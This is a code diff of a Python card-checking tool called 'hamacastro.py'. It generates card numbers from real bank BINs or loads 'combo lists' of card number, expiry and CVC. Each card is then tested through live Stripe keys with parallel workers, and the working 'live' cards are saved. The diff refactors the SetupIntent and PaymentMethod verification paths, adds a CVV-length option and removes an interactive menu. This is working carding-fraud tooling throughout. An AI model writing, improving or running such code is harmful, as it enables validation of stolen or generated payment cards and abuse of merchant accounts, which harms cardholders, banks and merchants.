@@ -6,7 +6,6 @@ Zero-prompt build: reads key.txt / --key, runs with defaults. No interactive ech
   python hamacastro.py --set-key sk_live_xxx     # save key once
   python hamacastro.py                            # run (BIN 414720, 10 cards)
   python hamacastro.py -b 378282 -n 25 -w 6       # custom run
-  python hamacastro.py --menu                     # prompts, if your terminal echoes
 """
 from __future__ import annotations
 
@@ -37,9 +36,11 @@ except ImportError:  # pragma: no cover
     from stripe import _error as serr
 
 stripe.max_network_retries = 1
+stripe.api_version = "2024-06-20"
 console = Console()
 
 KEY_FILE = Path("key.txt")
+RETURN_URL = "https://example.com/return"
 
 LOGO = [
     "+----------------------------+",
@@ -52,27 +53,27 @@ LOGO_COLORS = ["#7c3aed", "#a78bfa", "#8b5cf6", "#7c3aed"]
 DEFAULT_BIN = "414720"
 DEFAULT_COUNT = 10
 DEFAULT_WORKERS = 5
+DEFAULT_CVV_LEN = 3
 
 # --------------------------------------------------------------------------
 # BIN database — add your own: prefix -> meta
 # --------------------------------------------------------------------------
 BIN_DB: dict[str, dict] = {
-    "414720": {"brand": "visa", "type": "credit", "bank": "Chase", "country": "US", "level": "SIGNATURE", "length": 16, "cvv": 3},
-    "426684": {"brand": "visa", "type": "credit", "bank": "Bank of America", "country": "US", "level": "CLASSIC", "length": 16, "cvv": 3},
-    "435605": {"brand": "visa", "type": "debit", "bank": "Wells Fargo", "country": "US", "level": "CLASSIC", "length": 16, "cvv": 3},
-    "476173": {"brand": "visa", "type": "credit", "bank": "Capital One", "country": "US", "level": "PLATINUM", "length": 16, "cvv": 3},
-    "519123": {"brand": "mastercard", "type": "credit", "bank": "Citi", "country": "US", "level": "STANDARD", "length": 16, "cvv": 3},
-    "542523": {"brand": "mastercard", "type": "credit", "bank": "HSBC", "country": "GB", "level": "STANDARD", "length": 16, "cvv": 3},
-    "222300": {"brand": "mastercard", "type": "credit", "bank": "Barclays", "country": "GB", "level": "WORLD", "length": 16, "cvv": 3},
-    "378282": {"brand": "amex", "type": "credit", "bank": "American Express", "country": "US", "level": "GOLD", "length": 15, "cvv": 4},
-    "371449": {"brand": "amex", "type": "credit", "bank": "American Express", "country": "US", "level": "PLATINUM", "length": 15, "cvv": 4},
-    "601111": {"brand": "discover", "type": "credit", "bank": "Discover", "country": "US", "level": "STANDARD", "length": 16, "cvv": 3},
-    "353011": {"brand": "jcb", "type": "credit", "bank": "JCB", "country": "JP", "level": "STANDARD", "length": 16, "cvv": 3},
-    "305693": {"brand": "diners", "type": "credit", "bank": "Diners Club", "country": "US", "level": "STANDARD", "length": 14, "cvv": 3},
+    "414720": {"brand": "visa", "type": "credit", "bank": "Chase", "country": "US", "level": "SIGNATURE", "length": 16},
+    "426684": {"brand": "visa", "type": "credit", "bank": "Bank of America", "country": "US", "level": "CLASSIC", "length": 16},
+    "435605": {"brand": "visa", "type": "debit", "bank": "Wells Fargo", "country": "US", "level": "CLASSIC", "length": 16},
+    "476173": {"brand": "visa", "type": "credit", "bank": "Capital One", "country": "US", "level": "PLATINUM", "length": 16},
+    "519123": {"brand": "mastercard", "type": "credit", "bank": "Citi", "country": "US", "level": "STANDARD", "length": 16},
+    "542523": {"brand": "mastercard", "type": "credit", "bank": "HSBC", "country": "GB", "level": "STANDARD", "length": 16},
+    "222300": {"brand": "mastercard", "type": "credit", "bank": "Barclays", "country": "GB", "level": "WORLD", "length": 16},
+    "378282": {"brand": "amex", "type": "credit", "bank": "American Express", "country": "US", "level": "GOLD", "length": 15},
+    "371449": {"brand": "amex", "type": "credit", "bank": "American Express", "country": "US", "level": "PLATINUM", "length": 15},
+    "601111": {"brand": "discover", "type": "credit", "bank": "Discover", "country": "US", "level": "STANDARD", "length": 16},
+    "353011": {"brand": "jcb", "type": "credit", "bank": "JCB", "country": "JP", "level": "STANDARD", "length": 16},
+    "305693": {"brand": "diners", "type": "credit", "bank": "Diners Club", "country": "US", "level": "STANDARD", "length": 14},
 }
 
 DEFAULT_LENGTH = {"amex": 15, "diners": 14}
-DEFAULT_CVV = {"amex": 4}
 
 # --------------------------------------------------------------------------
 # Luhn
@@ -161,7 +162,8 @@ def parse_fixed_expiry(raw: str | None) -> tuple[int, int] | None:
 
 def generate_cards(bin_prefix: str, count: int,
                    expiry_mode: str = "random",
-                   fixed_expiry: str | None = None) -> list[dict]:
+                   fixed_expiry: str | None = None,
+                   cvv_len: int = DEFAULT_CVV_LEN) -> list[dict]:
     prefix = re.sub(r"\D", "", bin_prefix)
     if len(prefix) < 4:
         raise ValueError("BIN must be at least 4 digits")
@@ -169,7 +171,6 @@ def generate_cards(bin_prefix: str, count: int,
     meta = bin_lookup(prefix)
     brand = meta["brand"] if meta else infer_brand(prefix)
     length = (meta or {}).get("length") or DEFAULT_LENGTH.get(brand, 16)
-    cvv_len = (meta or {}).get("cvv") or DEFAULT_CVV.get(brand, 3)
     if length <= len(prefix):
         raise ValueError(f"BIN too long for a {length}-digit {brand} card")
 
@@ -231,7 +232,7 @@ STATUS_STYLE = {
     "DO_NOT_HONOR": "#f97316", "CCV_MISMATCH": "#facc15",
     "PROCESSING_ERROR": "#f97316", "RATE_LIMIT": "#facc15",
     "INVALID": "#ef4444", "EXPIRED": "#ef4444", "BAD_KEY": "#ef4444",
-    "UNKNOWN": "#64748b", "NET_ERROR": "#64748b",
+    "BAD_REQUEST": "#ef4444", "UNKNOWN": "#64748b", "NET_ERROR": "#64748b",
 }
 
 STATUS_LABEL = {
@@ -239,10 +240,15 @@ STATUS_LABEL = {
     "INSUFFICIENT_FUNDS": "NO FUNDS", "DO_NOT_HONOR": "DO NOT HONOR",
     "CCV_MISMATCH": "CCV MISMATCH", "EXPIRED": "EXPIRED", "INVALID": "INVALID",
     "PROCESSING_ERROR": "PROC ERR", "RATE_LIMIT": "RATE LIMIT",
-    "BAD_KEY": "BAD KEY", "NET_ERROR": "NET ERR", "UNKNOWN": "UNKNOWN",
+    "BAD_KEY": "BAD KEY", "BAD_REQUEST": "BAD REQUEST",
+    "NET_ERROR": "NET ERR", "UNKNOWN": "UNKNOWN",
 }
 
 LIVE_STATUSES = {"LIVE", "3DS"}
+
+
+def _clean(message: str) -> str:
+    return re.sub(r"^Request req_\w+:\s*", "", message or "")
 
 
 def classify(exc: Exception) -> tuple[str, str]:
@@ -250,7 +256,7 @@ def classify(exc: Exception) -> tuple[str, str]:
         err = (getattr(exc, "json_body", None) or {}).get("error", {}) or {}
         code = getattr(exc, "code", None) or err.get("code") or ""
         decline = getattr(exc, "decline_code", None) or err.get("decline_code") or ""
-        msg = err.get("message") or getattr(exc, "user_message", "") or str(exc)
+        msg = _clean(err.get("message") or getattr(exc, "user_message", "") or str(exc))
         if code in CARD_ERROR_STATUS:
             return CARD_ERROR_STATUS[code], msg
         if code == "card_declined":
@@ -258,19 +264,40 @@ def classify(exc: Exception) -> tuple[str, str]:
         if code == "processing_error":
             return "PROCESSING_ERROR", msg
         return "DECLINED", msg
+    if isinstance(exc, serr.InvalidRequestError):
+        err = (getattr(exc, "json_body", None) or {}).get("error", {}) or {}
+        return "BAD_REQUEST", _clean(err.get("message") or str(exc))
     if isinstance(exc, serr.RateLimitError):
         return "RATE_LIMIT", "too many requests — lower workers"
     if isinstance(exc, serr.AuthenticationError):
         return "BAD_KEY", "key rejected"
     if isinstance(exc, (serr.APIConnectionError, TimeoutError)):
         return "NET_ERROR", "cannot reach Stripe"
-    return "UNKNOWN", f"{type(exc).__name__}: {exc}"
+    return "UNKNOWN", _clean(f"{type(exc).__name__}: {exc}")
 
 
 # --------------------------------------------------------------------------
 # Verification
 # --------------------------------------------------------------------------
-def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
+def attach_card(payload: dict, api_key: str) -> tuple[str, str, str]:
+    pm = stripe.PaymentMethod.create(type="card", card=payload, api_key=api_key)
+    return "LIVE", f"attached · {pm.card.brand} {pm.card.funding}", pm.id
+
+
+def setup_intent(payload: dict, api_key: str) -> tuple[str, str, str]:
+    si = stripe.SetupIntent.create(
+        payment_method_types=["card"],
+        payment_method_data={"type": "card", "card": payload},
+        confirm=True,
+        usage="off_session",
+        return_url=RETURN_URL,
+        api_key=api_key,
+    )
+    status = "3DS" if si.status == "requires_action" else "LIVE"
+    return status, f"SetupIntent {si.status}", si.id
+
+
+def check_card(card: dict, api_key: str, mode: str = "pm") -> dict:
     started = time.perf_counter()
     number = card["number"]
     meta = bin_lookup(number) or {}
@@ -301,22 +328,13 @@ def check_card(card: dict, api_key: str, mode: str = "setup") -> dict:
 
     try:
         if mode == "setup":
-            si = stripe.SetupIntent.create(
-                payment_method_types=["card"],
-                payment_method_data={"type": "card", "card": payload},
-                confirm=True, usage="off_session",
-                api_key=api_key,
-            )
-            result["status"] = "3DS" if si.status == "requires_action" else "LIVE"
-            result["message"] = f"SetupIntent {si.status}"
-            result["ref"] = si.id
+            try:
+                status, msg, ref = setup_intent(payload, api_key)
+            except serr.InvalidRequestError:
+                status, msg, ref = attach_card(payload, api_key)
         else:
-            pm = stripe.PaymentMethod.create(
-                type="card", card=payload, api_key=api_key,
-            )
-            result["status"] = "LIVE"
-            result["message"] = f"attached · {pm.card.brand} {pm.card.funding}"
-            result["ref"] = pm.id
+            status, msg, ref = attach_card(payload, api_key)
+        result["status"], result["message"], result["ref"] = status, msg, ref
     except Exception as exc:  # noqa: BLE001
         result["status"], result["message"] = classify(exc)
     finally:
@@ -361,8 +379,7 @@ def print_result(index: int, total: int, res: dict) -> None:
     console.print(line)
 
     if res["message"]:
-        console.print(Text("    " + res["message"][:max(20, console.width - 4)],
-                           style="#6f7d90"))
+        console.print(Text("    " + res["message"], style="#6f7d90"))
 
 
 def run_job(cards: list[dict], api_key: str, mode: str, workers: int) -> list[dict]:
@@ -397,6 +414,8 @@ def show_summary(results: list[dict], elapsed: float) -> None:
     body.append(f"live       {counts['LIVE'] + counts['3DS']}\n", style="bold #22c55e")
     body.append(f"declined   {declined}\n", style="#f97316")
     body.append(f"invalid    {counts['INVALID'] + counts['EXPIRED']}\n", style="#ef4444")
+    if counts["BAD_REQUEST"]:
+        body.append(f"bad req    {counts['BAD_REQUEST']}\n", style="#ef4444")
     body.append(f"elapsed    {elapsed:.1f}s\n", style="dim")
     if elapsed:
         body.append(f"rate       {len(results) / elapsed:.1f} cards/s", style="dim")
@@ -431,7 +450,7 @@ def validate_key(key: str) -> tuple[bool, str]:
         return False, "cannot reach Stripe"
     except serr.InvalidRequestError as exc:
         if "permission" not in str(exc).lower():
-            return False, str(exc)
+            return False, _clean(str(exc))
     except Exception as exc:  # noqa: BLE001
         return False, f"{type(exc).__name__}: {exc}"
     return True, "LIVE" if "_live_" in key else "TEST"
@@ -470,63 +489,6 @@ def save_csv(results: list[dict]) -> None:
 
 
 # --------------------------------------------------------------------------
-# Interactive menu (optional)
-# --------------------------------------------------------------------------
-def ask(label: str, default: str = "") -> str:
-    suffix = f" [{default}]" if default else ""
-    try:
-        raw = input(f"{label}{suffix}: ").strip()
-    except EOFError:
-        return default
-    return raw or default
-
-
-def menu(api_key: str) -> int:
-    while True:
-        print()
-        console.print(Panel(
-            Text.from_markup(
-                "[#a78bfa]1[/] generate from BIN\n"
-                "[#a78bfa]2[/] paste combo list\n"
-                "[#a78bfa]0[/] exit"
-            ),
-            title="[#8b5cf6]menu[/]", border_style="#4c1d95", box=box.ROUNDED,
-        ))
-        choice = ask("choice", "1")
-
-        if choice == "0":
-            return 0
-
-        try:
-            if choice == "2":
-                print("  one combo per line, empty line to finish")
-                lines = []
-                while True:
-                    line = ask(">")
-                    if not line:
-                        break
-                    lines.append(line)
-                cards = parse_combos("\n".join(lines))
-                if not cards:
-                    raise ValueError("no valid combo found")
-            else:
-                show_bin_table()
-                cards = generate_cards(ask("BIN", DEFAULT_BIN),
-                                       int(ask("count", str(DEFAULT_COUNT)) or DEFAULT_COUNT))
-        except ValueError as exc:
-            print(f"  {exc}")
-            continue
-
-        print()
-        started = time.perf_counter()
-        results = run_job(cards, api_key, "setup", DEFAULT_WORKERS)
-        print()
-        show_summary(results, time.perf_counter() - started)
-        save_live_only(results)
-        save_csv(results)
-
-
-# --------------------------------------------------------------------------
 # Entry point
 # --------------------------------------------------------------------------
 def main() -> int:
@@ -541,12 +503,14 @@ def main() -> int:
     parser.add_argument("-w", "--workers", type=int, default=DEFAULT_WORKERS)
     parser.add_argument("-k", "--key", help="Stripe secret key")
     parser.add_argument("--set-key", help="save this key to key.txt and exit")
-    parser.add_argument("--mode", choices=["setup", "pm"], default="setup")
+    parser.add_argument("--mode", choices=["pm", "setup"], default="pm",
+                        help="pm = attach (default, safest), setup = real $0 auth")
+    parser.add_argument("--cvv-len", type=int, default=DEFAULT_CVV_LEN,
+                        help="CVC digits (default 3)")
     parser.add_argument("--combo", help="file with combos number|mm|yy|cvc")
     parser.add_argument("--fixed-expiry", help="MM/YY instead of random")
     parser.add_argument("--json", action="store_true", help="raw JSON lines")
     parser.add_argument("--csv", action="store_true", help="save full CSV at the end")
-    parser.add_argument("--menu", action="store_true", help="interactive prompts")
     parser.add_argument("--bins", action="store_true", help="list preset BINs and exit")
     args = parser.parse_args()
 
@@ -570,7 +534,6 @@ def main() -> int:
     if not key:
         console.print("  [#ef4444]no key found[/]")
         console.print("  save one first:  [bold]python hamacastro.py --set-key sk_live_xxx[/]")
-        console.print("  or pass it:      [bold]python hamacastro.py -k sk_live_xxx[/]")
         return 1
 
     ok, info = validate_key(key)
@@ -580,19 +543,16 @@ def main() -> int:
     console.print(f"  [#22c55e]✓ key ok[/] [dim]({info})[/]\n")
 
     try:
-        if args.menu:
-            return menu(key)
-
         if args.combo:
             cards = parse_combos(Path(args.combo).read_text(encoding="utf-8"))
         else:
             bin_prefix = args.bin or DEFAULT_BIN
             cards = generate_cards(bin_prefix, args.count,
                                    "fixed" if args.fixed_expiry else "random",
-                                   args.fixed_expiry)
+                                   args.fixed_expiry, max(3, args.cvv_len))
 
         console.print(f"  [dim]{len(cards)} card(s) · BIN {args.bin or DEFAULT_BIN} · "
-                      f"{args.workers} workers · {args.mode}[/]\n")
+                      f"{args.workers} workers · {args.mode} · cvc{args.cvv_len}[/]\n")
 
         if args.json:
             with ThreadPoolExecutor(max_workers=args.workers) as pool:
